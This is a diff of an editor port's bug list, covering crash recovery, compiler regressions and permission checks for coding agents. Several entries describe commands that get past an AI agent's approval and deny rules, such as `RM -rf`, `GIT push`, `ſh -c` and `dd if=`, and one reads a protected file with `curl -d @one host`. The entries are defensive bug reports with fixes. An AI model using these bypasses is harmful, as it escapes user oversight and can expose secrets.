@@ -6,6 +6,35 @@ Bugs in red, vimlet, Rust libraries and Blood that came up during the port. Noth
 
 ## Can lose work, hang or crash the installed red
 
+### red 0.18.0 and the port up to the ninth package: an agent's `RM -rf` runs without a question in a terminal that you handed over
+
+- **Where:** `looks_destructive` in `src/agent_tools/terminal.rs`, and in the port in `red/terminal/approval/checks.blood`. Both look for `rm`, `sudo` and `doas` in small letters. A Mac's disk usually ignores the case, so `RM` starts `rm`.
+- **What happens:** you hand one of your terminals to Claude Code or Codex so that it may run commands there. Red still asks before `rm -rf x` and `sudo ls`. With `RM -rf x` or `SUDO ls` it doesn't, and the command runs.
+- **Since when:** in the port since it has terminals, in red's releases since 0.18.0.
+- **Way out:** hand no terminal over, or watch what runs there.
+- **Shortest test:** `tools/check-editor RED asks_before_harm`, with the stand-ins for both agents. It deletes a file of its own.
+- **Status:** confirmed on macOS with Codex's stand-in in the installed port e5926675, and with small tests for both agents. `sudo` only with the small tests. Rust red 0.18.0 has the same code there and wasn't tried. No model was ever seen writing a command that way.
+- **Fixed in red** with #661 (ac77eb881), which will be in 0.18.1. **The port** does the same from the tenth package on.
+
+### red 0.18.0 and the port up to the ninth package: `red --resume` refuses if the crashed session's folder is gone
+
+- **Where:** `src/startup.rs:61`, and in the port `prepare_session_editor` in `red/startup.blood`. Both change into the session's folder first, and end if that fails.
+- **What happens:** red crashes with unsaved text, and the folder in which it was started gets deleted or renamed, for example a worktree. From then on, every `red --resume` ends with "Error: No such file or directory (os error 2)". The text is still there, even if its file is in another folder. But red doesn't say which folder is missing, and it always chooses the same session again.
+- **Way out:** make an empty folder with the same path. Then `red --resume` shows the text. The path is the `cwd` in the newest `latest.json` under `sessions`, in red's settings folder.
+- **Shortest test:** `mkdir gone; cd gone; red ../text`, type a word, wait seven seconds, `kill -9`, `cd ..; rmdir gone; red --resume`.
+- **Status:** confirmed on macOS with the finished Rust red 0.18.0 and the ninth package. Both refused twice, and both showed the text once the folder was there again.
+- **Fix:** start in the current folder, say which one is missing, and leave the saved session of the current folder alone.
+- **For the port** that should come with `unsaved-after-crash`. There, a crashed session goes before newer ones, so one like this would block all others.
+
+### red 0.18.0 and the port up to the ninth package: `red --stop` on a full disk ends the session, and unsaved text is lost
+
+- **Where:** `shutdown` in `src/editor.rs`, and in the port `finish_session_writes` in `red/editor/session/snapshot.blood`. Both only log it when the last recovery copy can't be saved. By then `--stop` has its answer already.
+- **What happens:** a detached session has unsaved text, and the disk is full. `red --stop NAME` ends it with status 0 and no message. What didn't fit onto the disk is gone, also for `red --resume`. While you type, red does warn: "Crash recovery is not being saved; check free space and permissions or reduce open-buffer size".
+- **Way out:** make room before you stop the session, or attach and save with `:w` first.
+- **Shortest test:** a home on a disk image of 24 MB, `red --detach=work text`, wait about five seconds, fill the disk, type a word, detach, `red --stop work`, make room, `red --resume`. Rust red shows the file as it is on the disk. In the port a single word survived, because its journal still had room for it. Of a line and 3,000 pasted lines, only the first line came back.
+- **Status:** confirmed by Port catch-up on macOS with the finished Rust red 0.18.0 and the eighth package. The ninth has the same code there and wasn't tried.
+- **Fix:** save before the answer. If that fails, `--stop` says why and the session goes on. Planned for the port in a branch on top of `stop-waits`.
+
 ### red 0.17.0 and newer (881ac1915): `d`, `c`, `y`, `>` or `<` in the listing of a folder locks the keyboard
 
 - **Where:** `drive_file_vim` in `src/editor/file_vim.rs:404` (245 in 0.17.0). In a listing it refuses every key before Vimlet sees it. But the operator already waits for its motion by then, and so every key after it goes there too: Escape, Ctrl-C and `:`.
@@ -27,6 +56,52 @@ Bugs in red, vimlet, Rust libraries and Blood that came up during the port. Noth
 - **Status:** confirmed on macOS with the recorder's copy of 881ac1915: still there 20 seconds later, both when the terminal closes at once and after 14 seconds. Not tried on Linux.
 - **Fix:** end after several empty reads right after each other. A single one can be a Ctrl-D in line mode.
 - **The port** had this too, up to the eighth package. Its check only asked `poll`, which says nothing about it on macOS, so red ended only when it had something to draw. A Ctrl-D in line mode also left it without a keyboard for good. Both are repaired since `closed-terminal`, with tests in `tools/check-tty` and `tools/check-editor`.
+
+### The check `blood_moments` can fail if the computer stalls
+
+- **Where:** `shapes_after` in `tools/check-editor`, and `MAX_STEPS_PER_FRAME` and `GIVE_UP` in `red/blood_mode/flow.blood`.
+- **What happens:** the check waits a fixed time for each piece of the animation, and then wants a second without any drawing. If red falls behind, it draws the blood more slowly instead of jumping, for up to 9 seconds, as Rust red's `flow.rs` does. Then it's still drawing when the check wants silence: "red still draws".
+- **Measured:** after `:blood`, red normally stops drawing after 4.6 seconds, and the check waits 6.5. With red stopped for 2.5 seconds in the middle, it stops after 7.1. The ninth package and the tenth's candidate do the same.
+- **Seen:** once on 2026-12-28 with a724cacf, on a Mac with other work. After that 23 of 23 passed, and 23 of 23 with the ninth.
+- **Status:** likely the cause, not proven, because the failed run has no times. Only the check is affected. It stays as it is for now.
+
+### The check `one_last_snapshot` can fail on a loaded computer
+
+- **Where:** `one_last_snapshot` in `tools/check-editor`, and `save_last_values` in `red/editor/prompt/saves.blood`.
+- **What happens:** when red quits, it waits at most 100 ms for the preferences to be saved. If that takes longer, it writes the session with the mark that a plugin's value isn't saved yet, and later a corrected session. The check wants to see only one. Nothing gets lost.
+- **Seen:** once on 2026-12-28 with the ninth package, on a loaded Mac. The files of that run show the corrected session with all values. After that it passed 20 of 20, and 20 of 20 with the eighth package, which has the same code.
+- **Status:** explained from the code and those files. The 100 ms weren't measured in that run.
+
+### The port up to the ninth package: letters typed within milliseconds before the window closes are lost
+
+- **Where:** `run_turns` in `red/editor/interactive_turns.blood` and `drain_input` in `red/editor/run_loop.blood`. Red reads many keys at once, handles them for a few milliseconds and draws. If drawing fails because the terminal is gone, red ends, and the keys that it has read but not handled are gone. After SIGHUP it's the same.
+- **What happens:** the check `closed_terminal` typed "unsaved" and closed the terminal in the same moment. `--resume` showed "uns". With the eighth package and SIGHUP, six runs each: the word was complete in 1 of 6 when the terminal closed at once, in 3 of 6 after 20 ms, and in all 6 after 200 ms and after a second.
+- **Rust red 0.17.0** had no session to resume in any of these 24 runs, not even a second after the word. That's the entry about closing the window or `kill`.
+- **Status:** confirmed on macOS. It stays as it is for the ninth package, because nobody types that fast before closing a window, and a repair changes the main loop.
+
+### red's `main` since #650 (b4459e206, not in 0.18.0): a short command from Claude Code can keep red busy for minutes
+
+- **Where:** `Line::read` and `Line::add` in `src/claude/rules.rs`. `eval`, `trap`, `alias` and the shells read their words as a line of their own, and the walk through the tree reads the same text again. Inside each other, that grows exponentially. `MAX_DEPTH` and `MAX_COMMANDS` don't count it.
+- **What happens:** with any rule for Bash that denies or asks, `eval $(eval $(eval $(… a)))` with 20 levels (161 bytes) takes 1.7 to 2 s, with 22 levels (177 bytes) 4.8 s, and with 40 levels (320 bytes) it still ran after 40 s.
+- **Status:** confirmed with red's own `rules.rs` from b4459e206 in a small program. Not tried in the editor, so it's open whether only the agent's command waits or the whole screen.
+- **Fix:** a limit for all the text that one line may have read again, and "can't tell" beyond it.
+- **The port** does that (`MAX_READ_AGAIN`), on `claude-bash-rules`.
+
+### red's `main` since #650 (b4459e206, not in 0.18.0), and the port: some commands get past Claude Code's rules
+
+With a rule that denies `Bash(git push *)`, red says "clear" to these, and they do push. So in a terminal that the user handed over, they run without a question. In a new terminal, red asks as for any command, but doesn't name the rule.
+
+- **Other case, on a Mac:** `GIT push x`, `Git push x`, `NICE git push x`, `ENV git push x`, `SH -c 'git push x'`, `/bin/SH -c '…'`, and `ſh -c '…'` with U+017F. The disk takes these for the same programs, and red compares the letters. By reading only: `looks_destructive` in `src/agent_tools/terminal.rs` has the same gap for `RM -f` and `SUDO`.
+- **Options before the subcommand:** `git -C folder push x` and `git -c a=b push x`. Whether Claude Code's own Bash tool stops these is not tried. If it doesn't, red does the same as Claude Code.
+- **Commands in variables and other languages:** `PROMPT_COMMAND='git push x'`, `GIT_PAGER='git push x' git log`, `perl -e`, `python3 -c` and `awk` with `system(…)`. Red's verdict is tried, that they push is not. What a script runs is out of sight for red on purpose.
+
+With a rule that denies `Read(~/secrets/**)`, in a folder with a link `one` to `~/secrets/key`:
+
+- **A file glued to an option:** `dd if=one` is "clear" and shows the file. `cat one` is "can't tell", as it should be. `grep --file=one x`, `grep -fone x` and `curl -d @one host` are "clear" too, but only the verdict is tried.
+- **A whole folder:** `grep -r x`, `git grep x` and `tar cf - sub` are "clear", also if a protected folder is further down. Tried to the end with `grep -rh`.
+
+**Status:** the verdicts come from red's own `rules.rs` in a small program, and the port gives the same ones. The pushes went to an empty repository on this Mac. Not tried in the editor.
+**Idea for the first one:** on a Mac, a command's name with a capital letter or a letter outside ASCII is a doubt. `Rscript` then only gets one more question.
 
 ### red with Flare (881ac1915, 519f91520 and 23ff7163f): the editor hangs when a finished search isn't needed any more
 
@@ -99,6 +174,29 @@ The first three were found by Ada in the review `safe-saves-review`, by reading.
   - **Rust red** has no journal. Reading ours twice for each snapshot would take time and only make the gap smaller, so it stays.
 
 On a drive that doesn't number its files, red asks before it repairs a file that its own save broke, as for any file that somebody else has changed. That's the safe side, and `:w!` still works. The second review tried this one.
+
+### Port: going back two versions after a crash can leave new text unprotected (known limit)
+
+- **Where:** 443a92b2, the first version that reads short snapshots. It doesn't know yet that a session has to keep version 2 (`leaves_short_snapshot` in `red/session/write_directory.blood`, since f4832fa2).
+- **What happens,** in exactly this order:
+    1. The new port, with the second step of improvement 35, has a file of at least 1 MB without unsaved changes. Its `latest.json` is short and has version 2.
+    2. It crashes, and `red --resume` runs with 443a92b2. That version reads the short snapshot and shows the right text.
+    3. Its first snapshot is whole and has version 1. The short one becomes `previous.json`, with version 2.
+    4. 443a92b2 crashes too, before its second snapshot. The second one would make `previous.json` version 1 as well, and the gap would be closed.
+    5. `red --resume` runs with a port from before 443a92b2, such as 288d2aac. It can read `latest.json`, so it shows the text and lets you type. But it refuses to write a snapshot because of `previous.json`, and says "Crash recovery is not being saved".
+    6. If that port crashes as well, what was typed in step 5 is gone. Everything from before is still there.
+- **How to avoid it:** don't go back further than 443a92b2, the sixth package. Going back one version is safe: 443a92b2 reads the session and protects it, and an older version stops with a message.
+- **Status:** confirmed with finished programs on 2026-12-27, in one of six cases. It stays as it is, because an installed 443a92b2 can't be changed any more.
+
+### Port: Rust red in the port's own folder can leave a session that an old port can't protect (known limit)
+
+- **What happens,** in exactly this order:
+    1. The port leaves a session with a short snapshot, and Rust red goes on with it.
+    2. Rust red writes one snapshot and stops. Its `latest.json` has no journal block, and the short one with version 2 is `previous.json`.
+    3. A port from before 443a92b2 opens the session. It moves the journal to `failed-journals`, and can't write its first snapshot.
+- **It ends** with the next snapshot that Rust red writes, because then `previous.json` is one of its own.
+- **When it can happen:** only if somebody points Rust red at the port's folder. The port has one of its own.
+- **Status:** found by the second review of improvement 35, 2026-12-27. Accepted by Port core.
 
 ### Port and red: another program that writes into the same file during a save can spoil it, and red says "written"
 
@@ -1379,14 +1477,14 @@ Read in `src/editor/terminal_windows.rs` and `src/editor/agent_watch.rs` by the 
 
 ## Blood
 
-Found in 0.0.19. Issues #917, #717 and #1610 are still open in 0.0.22, and #917 still gives the wrong result there. #403 is fixed after 0.0.22, so the next version brings that.
+Found in 0.0.19. Issues #917, #717 and #1610 are still open. Tried again with 0.0.25 on 2026-12-28: #917 and #717 still give the wrong result there, and #1610 is still refused. #403 and the loop over pairs are fixed.
 
 ### A call can change its own earlier argument (issue #917)
 
 - **Where:** the compiler
 - **What happens:** in `f(p, g(mut p))`, `f` gets `p` as `g` left it. Blood should refuse the call, as Rust does, or pass the value from before.
 - **Shortest test:** `struct P { n: u64 }`, `fn bump(mut p: P) -> u64 { p.n += 1; p.n }` and `fn both(p: P, m: u64) -> u64 { p.n * 10 + m }`. With `n` at 1, `both(p, bump(mut p))` gives 22 instead of 12. Plain numbers aren't affected.
-- **Status:** confirmed. The issue is open.
+- **Status:** confirmed, also in 0.0.25. The issue is open.
 - **The port** works around it: copy the value first (`PORTING.md`).
 
 ### C can read memory that Blood has already freed (issue #717)
@@ -1394,7 +1492,7 @@ Found in 0.0.19. Issues #917, #717 and #1610 are still open in 0.0.22, and #917 
 - **Where:** the compiler
 - **What happens:** a local `Vec` or `Bytes` is freed after its last use in Blood, even if C still has a pointer to it. The guide says it lives until the end of the scope.
 - **Shortest test:** give a C function the `view_of()` of a 64-byte `Bytes` of `A`, and let it keep the pointer. Don't use the `Bytes` again. Then fill 50 other `Bytes` with `B`, and let C read the first one: it finds a `B`.
-- **Status:** confirmed, in debug and release builds. The issue is open.
+- **Status:** confirmed, in debug and release builds, also in 0.0.25. The issue is open.
 - **The port** works around it: use the buffer again after the C call (`PORTING.md`).
 
 ### `blood test` passes when the tested code ends the program with 0 (issue #403)
@@ -1402,7 +1500,7 @@ Found in 0.0.19. Issues #917, #717 and #1610 are still open in 0.0.22, and #917 
 - **Where:** the test runner
 - **What happens:** the checks after `exit(0)` never run, and the test counts as passed.
 - **Shortest test:** a test that calls a function with `std.os.exit(0)` in it and then says `assert false`. It passes.
-- **Status:** confirmed. The issue is closed, and the version after 0.0.22 brings the fix.
+- **Status:** fixed. It passes in 0.0.22, and 0.0.25 says "test process exited with status 0 before returning".
 - **The port** works around it: the check also compares how many tests ran (`PLAN.md`, "Risks").
 
 ### `blood test` also builds tests that nobody chose, and can need three times the memory
@@ -1419,7 +1517,7 @@ Found in 0.0.19. Issues #917, #717 and #1610 are still open in 0.0.22, and #917 
 - **Where:** the compiler of 0.0.21 and 0.0.22, in debug and release builds
 - **What happens:** in `while i < n { let j = i + 1; while j < n { … } }`, `i` carries on while a third loop around both raises `n`. The compiler ends the loop over `i` one step early, so the last index runs again in the next round. Nothing says so.
 - **Shortest test:** `EXAMPLE` in `tools/check-loops`. `s[0]` is 10 in 0.0.20 and 30 in 0.0.22.
-- **Status:** confirmed, and fixed in 0.0.23. There's nothing to report.
+- **Status:** fixed in 0.0.23. The shortest test fails with 0.0.22 and passes with 0.0.25, in a release build. There's nothing to report.
 - **The port** isn't affected: `tools/check-loops` found no such loop in `main` de4e223b, on macOS arm64. It runs before every package until the port is on 0.0.23 or newer.
 
 ### Programs for Intel Macs don't build, and neither do Linux programs on a Mac
@@ -1452,14 +1550,14 @@ Found in 0.0.19. Issues #917, #717 and #1610 are still open in 0.0.22, and #917 
 - **Where:** package `regex`, `RequiredLiteral` in `parse.blood`
 - **What happens:** its documentation says that each literal is "guaranteed to appear inside every match". When the list has several, they can be alternatives, so a match has only one of them. A search that skips lines without the first one loses matches.
 - **Shortest test:** `regex.parse_runtime_bytes("foo|bar")?.info().required_literals` has both `foo` and `bar`.
-- **Status:** confirmed. Found by Ada in the job `search-bodies`.
+- **Status:** confirmed, also in 0.0.25. Found by Ada in the job `search-bodies`.
 - **The port** uses the list only when it has a single entry.
 
 ### `regex` refuses `[[:foo:]]`, which Rust accepts
 
 - **Where:** package `regex`, named classes inside of brackets
 - **What happens:** a name that doesn't exist, as in `[[:foo:]]`, is an error. Rust's `regex` reads it as a class of the letters `:`, `f` and `o` in a class.
-- **Status:** confirmed by the recording `red/search/fixtures/refusals.jsonl`. The other 56 patterns there agree.
+- **Status:** still so in 0.0.25. Confirmed by the recording `red/search/fixtures/refusals.jsonl`. The other 56 patterns there agree.
 - **The port** shows an error for such a pattern in the search, where Rust red searches.
 
 ### `blood check` accepts a lock inside a lock that a native test refuses
@@ -1467,7 +1565,7 @@ Found in 0.0.19. Issues #917, #717 and #1610 are still open in 0.0.22, and #917 
 - **Where:** the compiler
 - **What happens:** `blood check` passes, but the native test ends with `malformed`, if the callback of one `with_mutex` calls `with_mutex` of another lock.
 - **Shortest test:** in `red/syntax/language_store_tests.blood`, write the body of `compile_locked_slot` directly into `hold_cold_slot`.
-- **Status:** reported by Ada, not confirmed by a test of its own.
+- **Status:** reported by Ada, not confirmed by a test of its own. A small one with two `Shared<Mutex<u64>>` passes in 0.0.22 and 0.0.25.
 - **The port** works around it: the inner callback is a function.
 
 ### The compiler refuses a borrowed text that a function clones (issue #1610)
@@ -1483,7 +1581,7 @@ Found in 0.0.19. Issues #917, #717 and #1610 are still open in 0.0.22, and #917 
   pub fn length(request: Request) -> u64 { text(request.language).len() }
   ```
 
-- **Status:** confirmed, also in 0.0.21. The issue is open.
+- **Status:** confirmed, also in 0.0.21 and 0.0.25. The issue is open.
 - **The port** works around it: `red/syntax/syntax_indent/indentation.blood` copies `request.language` first.
 - **Maybe the same cause:** the compiler also refuses a number that a callback of `Waiting.update` captures. `mark_dispatched` in `red/lsp/client/requests.blood` takes the entry out and puts it back instead.
 
@@ -1505,7 +1603,7 @@ Found in 0.0.19. Issues #917, #717 and #1610 are still open in 0.0.22, and #917 
 
 - **Where:** the compiler, error `invalid_bir (rule 33)`
 - **What happens:** `scan.stopping.load(.Relaxed)` passes `blood check` if `stopping` is a `view Atomic<bool>` in a struct. The build then stops, without a place in the code. With `Option<view Atomic<bool>>`, `check` refuses it too.
-- **Status:** seen in 0.0.22 with `red/syntax/explore/index/scan.blood`, no small test yet.
+- **Status:** confirmed in 0.0.22: `fn stops(scan: Scan) -> bool { scan.stopping.load(.Relaxed) }`. In 0.0.25, `check` refuses it too, says why, and names the way around. So it's a rule now.
 - **The port** passes the field to a small function that loads it (`is_set`).
 
 ### A failed `let assert` inside a loop over moved values reports a double free
@@ -1521,8 +1619,105 @@ Found in 0.0.19. Issues #917, #717 and #1610 are still open in 0.0.22, and #917 
 - **Where:** the package `walk`, `Ignore.add_line_range`
 - **What happens:** `!{public/a.key,b.key}` allows a `b.key` in any folder. In the crate that Rust red uses, a slash anywhere ties the whole pattern to the top folder, so only the topmost `b.key` is allowed. `private\/` excludes nothing, where Rust's crate reads it as `private/`.
 - **Shortest test:** the rules `*.key` and `!{public/a.key,b.key}`, and the file `private/b.key`.
-- **Status:** confirmed for Copilot's `excluded_patterns`, found by Ada. Git itself knows no braces. No issue filed.
+- **Status:** confirmed for Copilot's `excluded_patterns`, found by Ada. Git itself knows no braces. Still so in 0.0.25. No issue filed.
 - **The port** matches Copilot's patterns and the ignore files for agents with code of its own (`red/search/exclusions.blood`), which agrees with Rust red on 34,000 random lists and 36,000 paths. Project search, the file picker and an agent's file list still use `walk`.
+
+### New in 0.0.25: a value that has JSON in it counts as borrowed in generic code
+
+- **Where:** the compiler, error `live_view`
+- **What happens:** in code with a type parameter `T`, a struct that has both a `T` and a recursive type in it (JSON, or any tree) counts as borrowed from the table it was removed from. So the table can't be changed any more. It even happens if the function only gives back a `bool`.
+- **Shortest test:** 0.0.22 accepts it. Without `tree`, or with a normal type instead of `T`, 0.0.25 does too.
+
+  ```blood
+  pub enum Tree { Leaf, Node(Vec<Tree>) }
+  pub struct Running<T> { origin: T, tree: Tree }
+  pub fn put_back<T>(mut table: std.BTreeMap<u64, Running<T>>, id: u64) {
+      let .Some(running) = table.remove(id) else { return }
+      table.insert(id, move running)
+  }
+  ```
+
+- **Status:** confirmed in 0.0.25. No issue filed.
+- **The port** works around it: `T: Storable` says that `T` borrows nothing (`red/lsp`, `red/providers/shared/tools.blood`).
+
+### New in 0.0.25: a map inside a map can't be changed through `values_view_mut`
+
+- **Where:** the compiler, error `live_view`
+- **What happens:** `insert` into a `Map` that `values_view_mut` lent for writing is refused. `push` into a `Vec` is fine there, and so is passing the inner map to a function with `mut`.
+- **Shortest test:** `fn put(mut outer: Map<u64, Map<u64, u64>>, key: u64) { let slot = outer.ensure_default(key); let values = outer.values_view_mut(); values[slot].insert(1, 2) }`
+- **Status:** confirmed in 0.0.25, and accepted by 0.0.22. No issue filed.
+- **The port** works around it with a small function (`set_mark` in `red/editor/marks.blood`, `set_layout` in `red/onboarding/preferences/store.blood`).
+
+### New in 0.0.25: a cursor can't move its own borrowed text, in a trait's function or a closure
+
+- **Where:** the compiler, error `view_escapes`
+- **What happens:** a struct with two borrowed texts can set one from the other in a plain function. In a trait's function, such as `next` of `std.Iter`, that's refused with "keeps a borrow in param 0". The same goes for a closure that hands such a struct from outside to a plain function with `mut`. Nothing gets out in either case.
+- **Shortest test:**
+
+  ```blood
+  pub struct Walk { text: view str, chunk: view str }
+  impl std.Iter<u64> for Walk {
+      fn next(mut walk: Walk) -> Option<u64> { walk.chunk = walk.text
+          .None }
+  }
+  ```
+
+- **Status:** confirmed in 0.0.25, and accepted by 0.0.22. No issue filed. The closure is a case of its own, but probably has the same cause.
+- **The port** works around it: `rope.Chars` has a plain `next`, so a loop is `while chars.next() is .Some(c)` instead of `for c in chars`. `red/syntax/syntax_indent/events.blood` makes its `KeySource` inside the closure.
+
+### New in 0.0.25: `blood check` accepts a loop that `blood build` refuses with `LenderKilled`
+
+- **Where:** the compiler, error `unsupported ownership: BIR ownership rule LenderKilled`
+- **What happens:** `rule` in `red/filetype/config.blood` used one `scratch` for two searches in a loop. `blood check` passes, and then the build refuses the second search.
+- **Status:** seen in 0.0.25 with the commit before the workaround, no small test yet. 0.0.22 builds it.
+- **The port** works around it: the second search has a function with a scratch of its own (`matched_groups`).
+
+### Not a bug: since 0.0.23, an error that leaves `main` is printed without its values
+
+- **What happens:** `fail std.sys.io(.UnexpectedEof, "terminal closed")` in `main` prints `blood failure: std.sys.IoError`. In 0.0.22 it was `blood failure: { kind: UnexpectedEof, path: terminal closed }`. An enum of ours only shows its type too, not which of its cases it was. Debug and release builds do the same, on macOS and Linux.
+- **Status:** meant that way. Blood's release notes for 0.0.23 say it. Tried with 0.0.22 and 0.0.25.
+- **Crashes stay as they were:** a failed `assert`, an index out of range and an overflow still print their kind, the file, the line and a backtrace, also in release builds.
+- **The port:** `red` lets no error out of `main`. The probe in `pkg/tty_check` now prints the text itself, because `tools/check-tty` looks for it. `red/play_recordings.blood`, `pkg/embed_check`, `pkg/rope_time`, `pkg/vimlet_host/time.blood` and the old `probes` still let errors out. No check needs their text, but a missing file is only an `IoError` there, without its name.
+
+### From 0.0.22 to 0.0.25: what changes without a word from the compiler
+
+Release notes and `UPGRADE.md` of 0.0.23, 0.0.24 and 0.0.25, and the source of std and of the nine packages of Blood that we use, compared definition by definition. Small programs then ran with both versions. Code that uses one of these still compiles, and does something else.
+
+**These touch us:**
+
+- **JSON that is cut off inside a string, word or number fails with `found: .End`.** It was `.Other`. The place, which is where the string or word begins, and `expected` stay the same. `check_oversized` in `red/session/store.blood` took a damaged file above 256 MB that begins like that for one with only spaces so far, read on, and could then refuse to replace it. Five functions chose another message: `author_json_error`, `author_worker_json`, `installer_json_error`, `store_json_message` and the `syntax_error` of themes. All six now ask for the place too, which is right in both versions, and have tests that fail without that. `red/lsp/grammar.blood` prints the name of the token, so a damaged list of trusted grammars now says "found Token.End" there. That stays.
+  - Older than this move, and left as it is: for a string that is cut off, Rust red says "EOF while parsing a string" and points to the end. Only `author_json_error` does that too. The other four say "expected value" and point to where the string starts, or say something else that doesn't mention the end.
+- **`EPERM` is `IoKind.NotPermitted`.** It was `.Denied`, which now only means `EACCES`. Its text is "Operation not permitted". The two conditions that need both have both: `pkg/trash/folders.blood` and `red/text/buffer/disk.blood`.
+- **An error that leaves `main` is printed without its values:** the entry above.
+- **JPEGs are written with other rounding,** so the files differ by a few bytes. Only `red/images/upload.blood` writes any, for a picture that is too big as a PNG. It needs no change.
+- **`sin`, `cos` and `sin_cos` of `f32` can differ in the last digit.** Only the effects of `red/blood_mode` and `red/ui/guide` use them. Their tests pass.
+- **`remove_tree` names the file that it couldn't remove,** and no longer the folder. We only pass that on in messages.
+
+**These don't:**
+
+- The order of `Map` and `OrderedMap`, numbers as text and back, JSON that gets written, hashes, sorting, searching and replacing in texts, percent and base64 encoding: 130,300 lines of results, all the same.
+- Regular expressions: 12,681 patterns, half of them strings from our own code, each with up to six texts. Matches, groups and refusals are the same. The new limits only choose between ways to search.
+- Reading images: 351 PNG, JPEG, GIF and WebP files, most of them damaged. Pixels, refusals and the PNGs written from them are the same.
+- `jsonrpc`, `walk` and `semver` are only written differently, except that `walk` also skips an ignore file that gives `EPERM`. `tar`, `toml`, `watch` and `zip` have no change.
+- Five vowel signs of Kirat Rai (U+16D63 and U+16D67 to U+16D6A) are one column wide in std, not zero. We have our own table of widths, in `pkg/unicode`.
+- Child processes: std ignores `SIGPIPE` while it writes to one that was started with `spawn_stdin`. We only use `spawn_io`, which did that before.
+- On macOS, threads wait with `os_sync_wait_on_address` only, which needs macOS 14.4. On an older one the program shouldn't start at all, because the system's loader wouldn't find these functions (not tried). The installer asks for 15, and so did the program built with 0.0.22.
+
+Read, but not run: signals, suspending with Ctrl-Z, and the waiting of threads. For those there are `tools/check-tty`, the checks for sessions and crashes, and the tests of the editor.
+
+### `blood test` can repeat the whole check at each run
+
+- **Where:** the compiler, its store. The profile of `blood test --self-profile` then names a stage `fallback_full_stage`, and `check` is `0/1`.
+- **What happens:** after some edits Blood checks everything again at each test run and doesn't save the result. The tests are right, only slower: with `red/detach`, 54 s instead of 30 s in 0.0.25, and 75 s instead of 28 s in 0.0.22.
+- **Shortest way there:** run the tests twice, remove one test file, and run them twice again. A new function in `red/text` costs only about 1.4 s for each run, a new comment nothing.
+- **Status:** confirmed in 0.0.22 and 0.0.25, on 2026-12-28. No issue filed.
+- **Way around:** run `blood check` once. The next test run still checks everything, and the ones after it are quick.
+
+### Since 0.0.23 or later: `blood test` keeps no results for packages that link C
+
+- **Where:** the compiler. It says `test verdict cache disabled for red/detach: native link inputs could not be proved`.
+- **What happens:** it runs all tests each time. 0.0.22 takes 10 of the 51 results of `red/detach` from its cache. That made no difference in time that I could measure.
+- **Status:** seen in 0.0.25 with eight packages, not tried in 0.0.23 and 0.0.24. It stays the same with the C files of the grammars inside their package. No issue filed.
 
 ### Looking at a big struct copies it several times
 
